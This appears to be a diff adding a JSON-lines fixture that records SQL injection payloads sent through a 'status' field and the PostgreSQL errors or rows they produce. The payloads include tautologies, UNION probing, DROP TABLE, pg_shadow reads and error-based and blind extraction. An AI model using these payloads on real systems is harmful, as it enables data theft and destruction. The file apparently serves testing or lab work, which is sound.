+{"status": "active' AND 1=1 AND", "error": "PG::SyntaxError: ERROR:  unterminated quoted string at or near \"' ORDER BY created_at DESC\"\nLINE 1: ...leted_at IS NULL AND status = 'active' AND 1=1 AND' ORDER BY...\n                                                             ^"}
+{"status": "active' XOR 1=1--", "error": "PG::SyntaxError: ERROR:  syntax error at or near \"XOR\"\nLINE 1: ...rs WHERE deleted_at IS NULL AND status = 'active' XOR 1=1--'...\n                                                             ^"}
+{"status": "active' UNION SELECT @@version--", "error": "PG::UndefinedColumn: ERROR:  column \"version\" does not exist\nLINE 1: ...d_at IS NULL AND status = 'active' UNION SELECT @@version--'...\n                                                             ^"}
+{"status": "active' AND 1=1 LIMIT 1--", "rows": "active"}
+{"status": "active' PROCEDURE ANALYSE()--", "error": "PG::SyntaxError: ERROR:  syntax error at or near \"PROCEDURE\"\nLINE 1: ...rs WHERE deleted_at IS NULL AND status = 'active' PROCEDURE ...\n                                                             ^"}
+{"status": "active' INTO OUTFILE 'x'--", "error": "PG::SyntaxError: ERROR:  syntax error at or near \"INTO\"\nLINE 1: ...rs WHERE deleted_at IS NULL AND status = 'active' INTO OUTFI...\n                                                             ^"}
+{"status": "active' WAITFOR DELAY '0:0:5'--", "error": "PG::SyntaxError: ERROR:  syntax error at or near \"WAITFOR\"\nLINE 1: ...rs WHERE deleted_at IS NULL AND status = 'active' WAITFOR DE...\n                                                             ^"}
+{"status": "active' AND 1=1; DROP TABLE users--", "error": "PG::SyntaxError: ERROR:  cannot insert multiple commands into a prepared statement"}
+{"status": "active' AND \"a\"=\"a\"--", "error": "PG::UndefinedColumn: ERROR:  column \"a\" does not exist\nLINE 1: ...HERE deleted_at IS NULL AND status = 'active' AND \"a\"=\"a\"--'...\n                                                             ^"}
+{"status": "active' AND \"a\"=\"a", "error": "PG::SyntaxError: ERROR:  unterminated quoted identifier at or near \"\"a' ORDER BY created_at DESC\"\nLINE 1: ... deleted_at IS NULL AND status = 'active' AND \"a\"=\"a' ORDER ...\n                                                             ^"}
+{"status": "active' AND 1=1 -- comment 'quoted' \"x\"", "rows": "active"}
+{"status": "active' AND 0x31=49--", "rows": "active"}
+{"status": "active' AND 1e1=10--", "rows": "active"}
+{"status": "active' AND 1.5=1.5--", "rows": "active"}
+{"status": "active' AND .5=0.5--", "rows": "active"}
+{"status": "active' AND 1a=1--", "error": "PG::SyntaxError: ERROR:  trailing junk after numeric literal at or near \"1a\"\nLINE 1: ...HERE deleted_at IS NULL AND status = 'active' AND 1a=1--' OR...\n                                                             ^"}
+{"status": "active' AND [1]=1--", "error": "PG::SyntaxError: ERROR:  syntax error at or near \"[\"\nLINE 1: ...HERE deleted_at IS NULL AND status = 'active' AND [1]=1--' O...\n                                                             ^"}
+{"status": "active' AND {1}=1--", "error": "PG::SyntaxError: ERROR:  syntax error at or near \"{\"\nLINE 1: ...HERE deleted_at IS NULL AND status = 'active' AND {1}=1--' O...\n                                                             ^"}
+{"status": "active\",')((\".'", "error": "PG::SyntaxError: ERROR:  syntax error at or near \")\"\nLINE 1: ...s WHERE deleted_at IS NULL AND status = 'active\",')((\".'' OR...\n                                                             ^"}
+{"status": "active'\"),..(", "error": "PG::SyntaxError: ERROR:  unterminated quoted identifier at or near \"\"),..(' ORDER BY created_at DESC\"\nLINE 1: ...ers WHERE deleted_at IS NULL AND status = 'active'\"),..(' OR...\n                                                             ^"}
+{"status": "active' AND 'é'='é'--", "rows": "active"}
+{"status": "active' AND LENGTH('é')=1--", "rows": "active"}
+{"status": "1' or '1' = '1", "rows": "active closed paused"}
+{"status": "1' or '1' = '1' /*", "error": "PG::SyntaxError: ERROR:  unterminated /* comment at or near \"/*' ORDER BY created_at DESC\"\nLINE 1: ... deleted_at IS NULL AND status = '1' or '1' = '1' /*' ORDER ...\n                                                             ^"}
+{"status": "' UNION SELECT table_name,NULL,NULL,NULL,NULL,NULL,NULL FROM nope_tables--", "error": "PG::UndefinedTable: ERROR:  relation \"nope_tables\" does not exist\nLINE 1: ...ECT table_name,NULL,NULL,NULL,NULL,NULL,NULL FROM nope_table...\n                                                             ^"}
+{"status": "' AND 1=0 UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL--", "rows": "", "union": true}
+{"status": "active' AND status<>'active'--", "rows": ""}
+{"status": "' OR status='closed'--", "rows": "closed"}
+{"status": "' OR status<>'closed'--", "rows": "active paused"}
+{"status": "' OR status LIKE 'c%'--", "rows": "closed"}
+{"status": "' OR status IN ('closed','paused')--", "rows": "closed paused"}
+{"status": "' OR status IS NOT NULL--", "rows": "active closed paused"}
+{"status": "' OR deleted_at IS NULL--", "rows": "active closed paused"}
+{"status": "' OR deleted_at IS NOT NULL--", "rows": ""}
+{"status": "active' AND created_at IS NOT NULL--", "rows": "active"}
+{"status": "active' AND customers.status='active'--", "rows": "active"}
+{"status": "active' AND id IS NOT NULL--", "rows": "active"}
+{"status": "active' AND LENGTH(5)=1--", "error": "PG::UndefinedFunction: ERROR:  function length(integer) does not exist\nLINE 1: ...HERE deleted_at IS NULL AND status = 'active' AND LENGTH(5)=...\n                                                             ^\nHINT:  No function matches the given name and argument types. You might need to add explicit type casts."}
+{"status": "active' AND version()--", "error": "PG::DatatypeMismatch: ERROR:  argument of AND must be type boolean, not type text\nLINE 1: ...HERE deleted_at IS NULL AND status = 'active' AND version()-...\n                                                             ^"}
+{"status": "active' AND NOT 1--", "error": "PG::DatatypeMismatch: ERROR:  argument of NOT must be type boolean, not type integer\nLINE 1: ... deleted_at IS NULL AND status = 'active' AND NOT 1--' ORDER...\n                                                             ^"}
+{"status": "active' AND (1=1)=1--", "error": "PG::UndefinedFunction: ERROR:  operator does not exist: boolean = integer\nLINE 1: ...deleted_at IS NULL AND status = 'active' AND (1=1)=1--' ORDE...\n                                                             ^\nHINT:  No operator matches the given name and argument types. You might need to add explicit type casts."}
+{"status": "active' AND ASCII(1)=1--", "error": "PG::UndefinedFunction: ERROR:  function ascii(integer) does not exist\nLINE 1: ...HERE deleted_at IS NULL AND status = 'active' AND ASCII(1)=1...\n                                                             ^\nHINT:  No function matches the given name and argument types. You might need to add explicit type casts."}
+{"status": "active' AND IF(1=1,1,0)--", "error": "PG::UndefinedFunction: ERROR:  function if(boolean, integer, integer) does not exist\nLINE 1: ...HERE deleted_at IS NULL AND status = 'active' AND IF(1=1,1,0...\n                                                             ^\nHINT:  No function matches the given name and argument types. You might need to add explicit type casts."}
+{"status": "active' AND 1=1 INTERSECT SELECT 1--", "error": "PG::SyntaxError: ERROR:  each INTERSECT query must have the same number of columns\nLINE 1: ...LL AND status = 'active' AND 1=1 INTERSECT SELECT 1--' ORDER...\n                                                             ^"}
+{"status": "active' AND 1=1 EXCEPT SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL--", "rows": "active"}
+{"status": "active' GROUP BY 1 HAVING 1=1--", "rows": "active"}
+{"status": "active' GROUP BY 9--", "error": "PG::InvalidColumnReference: ERROR:  GROUP BY position 9 is not in select list\nLINE 1: ...deleted_at IS NULL AND status = 'active' GROUP BY 9--' ORDER...\n                                                             ^"}
+{"status": "active' GROUP BY 2--", "error": "PG::GroupingError: ERROR:  column \"customers.id\" must appear in the GROUP BY clause or be used in an aggregate function\nLINE 1: SELECT id, name, email, country, city, status, tier FROM cus...\n               ^"}
+{"status": "active' AND now() IS NOT NULL--", "rows": "active"}
+{"status": "active' AND char(65)='A'--", "error": "PG::SyntaxError: ERROR:  syntax error at or near \"=\"\nLINE 1: ...eted_at IS NULL AND status = 'active' AND char(65)='A'--' OR...\n                                                             ^"}
+{"status": "active' AND (SELECT 'a')=1--", "error": "PG::UndefinedFunction: ERROR:  operator does not exist: text = integer\nLINE 1: ..._at IS NULL AND status = 'active' AND (SELECT 'a')=1--' ORDE...\n                                                             ^\nHINT:  No operator matches the given name and argument types. You might need to add explicit type casts."}
+{"status": "active' AND 1=(SELECT 1 FROM nope)--", "error": "PG::UndefinedTable: ERROR:  relation \"nope\" does not exist\nLINE 1: ...S NULL AND status = 'active' AND 1=(SELECT 1 FROM nope)--' O...\n                                                             ^"}
+{"status": "active' AND (SELECT name FROM users LIMIT 1)='a'--", "error": "PG::InsufficientPrivilege: ERROR:  permission denied for table users"}
+{"status": "active' UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL FROM nope.users--", "error": "PG::UndefinedTable: ERROR:  relation \"nope.users\" does not exist\nLINE 1: ...ON SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL FROM nope.users...\n                                                             ^"}
+{"status": "active' UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL FROM pg_shadow--", "error": "PG::InsufficientPrivilege: ERROR:  permission denied for view pg_shadow"}
+{"status": "active' UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL FROM pg_authid--", "error": "PG::InsufficientPrivilege: ERROR:  permission denied for table pg_authid"}
+{"status": "active' UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL ORDER BY name--", "rows": "active", "union": true}
+{"status": "active' AND substring('abc' from 1 for -1)='a'--", "error": "PG::SubstringError: ERROR:  negative substring length not allowed"}
+{"status": "active' AND 1=1 AND (SELECT CASE WHEN (1=1) THEN 1/(SELECT 0) ELSE NULL END) IS NULL--", "error": "PG::DivisionByZero: ERROR:  division by zero"}
+{"status": "active' AND EXISTS(SELECT 1 WHERE 1=2)--", "rows": ""}
+{"status": "active' AND NOT EXISTS(SELECT 1 WHERE 1=2)--", "rows": "active"}
+{"status": "active' AND 1.5*2=3--", "rows": "active"}
+{"status": "active' AND 7/2=3 AND 7.0/2=3.5--", "rows": "active"}
+{"status": "active' AND (SELECT 1 FROM users WHERE name='a')=1--", "error": "PG::InsufficientPrivilege: ERROR:  permission denied for table users"}
+{"status": "active' AND date '2020-01-01' IS NOT NULL--", "rows": "active"}
+{"status": "active' AND trim(both ' ' from ' a ') IS NOT NULL--", "rows": "active"}
+{"status": "active' AND md5('a') IS NOT NULL--", "rows": "active"}
+{"status": "active' AND 'a' = 'a' = true--", "error": "PG::SyntaxError: ERROR:  syntax error at or near \"=\"\nLINE 1: ...ed_at IS NULL AND status = 'active' AND 'a' = 'a' = true--' ...\n                                                             ^"}
+{"status": "active' AND ('a' = 'a') = true--", "rows": "active"}
+{"status": "active' AND 1=1 -- ", "rows": "active"}
+{"status": "active' AND 1=1 --", "rows": "active"}
+{"status": "active'; DROP TABLE customers; --", "error": "PG::SyntaxError: ERROR:  cannot insert multiple commands into a prepared statement"}
+{"status": "active' AND 1.5+1=2.5--", "rows": "active"}
+{"status": "active' AND 7.0/2=3.5--", "rows": "active"}
+{"status": "active' AND 7.5::int=8--", "rows": "active"}
+{"status": "active' AND 2.5::int=2--", "rows": ""}
+{"status": "active' AND '1.5'::numeric=1.5--", "rows": "active"}
+{"status": "active' AND 1.5=1.50--", "rows": "active"}
+{"status": "active' AND -1.5<0--", "rows": "active"}
+{"status": "active' AND 0x1F=31--", "rows": "active"}
+{"status": "active' AND 10%4=2 AND 7.5%2=1.5--", "rows": "active"}
+{"status": "active' UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL FROM users u JOIN users v ON u.id=v.id WHERE u.name LIKE 'a%' ORDER BY 1 LIMIT 1--", "error": "PG::InsufficientPrivilege: ERROR:  permission denied for table users"}
+{"status": "active' AND 1 = '1.5'--", "error": "PG::InvalidTextRepresentation: ERROR:  invalid input syntax for type integer: \"1.5\"\nLINE 1: ... deleted_at IS NULL AND status = 'active' AND 1 = '1.5'--' O...\n                                                             ^"}
+{"status": "active' AND version()=1--", "error": "PG::UndefinedFunction: ERROR:  operator does not exist: text = integer\nLINE 1: ...ted_at IS NULL AND status = 'active' AND version()=1--' ORDE...\n                                                             ^\nHINT:  No operator matches the given name and argument types. You might need to add explicit type casts."}
+{"status": "active' AND 1.0=true--", "error": "PG::UndefinedFunction: ERROR:  operator does not exist: numeric = boolean\nLINE 1: ...E deleted_at IS NULL AND status = 'active' AND 1.0=true--' O...\n                                                             ^\nHINT:  No operator matches the given name and argument types. You might need to add explicit type casts."}
+{"status": "x' AND 1=1/0--", "error": "PG::DivisionByZero: ERROR:  division by zero"}
+{"status": "x' AND 1=(SELECT 1/0)--", "error": "PG::DivisionByZero: ERROR:  division by zero"}
+{"status": "x' AND 1=2 AND 1=1/0--", "rows": ""}
+{"status": "x' AND 1=2 AND 1=CAST(version() AS INT)--", "rows": ""}
+{"status": "active' AND 1=2 AND 1=CAST(version() AS INT)--", "rows": ""}
+{"status": "active' AND 1=CAST(version() AS INT) AND 1=2--", "rows": ""}
+{"status": "x' AND (1=1 OR 1=CAST(version() AS INT))--", "rows": ""}
+{"status": "x' OR 1=1 OR 1=CAST(version() AS INT)--", "rows": "active closed paused"}
+{"status": "x' AND 'a'='b' AND 1=1/0--", "rows": ""}
+{"status": "x' AND LENGTH('a')=2 AND 1=CAST(version() AS INT)--", "rows": ""}
+{"status": "active' AND 'a'+1=2--", "error": "PG::InvalidTextRepresentation: ERROR:  invalid input syntax for type integer: \"a\"\nLINE 1: ...HERE deleted_at IS NULL AND status = 'active' AND 'a'+1=2--'...\n                                                             ^"}
+{"status": "active' AND version()+1=2--", "error": "PG::UndefinedFunction: ERROR:  operator does not exist: text + integer\nLINE 1: ...ted_at IS NULL AND status = 'active' AND version()+1=2--' OR...\n                                                             ^\nHINT:  No operator matches the given name and argument types. You might need to add explicit type casts."}
+{"status": "active' AND '5'+1=6--", "rows": "active"}
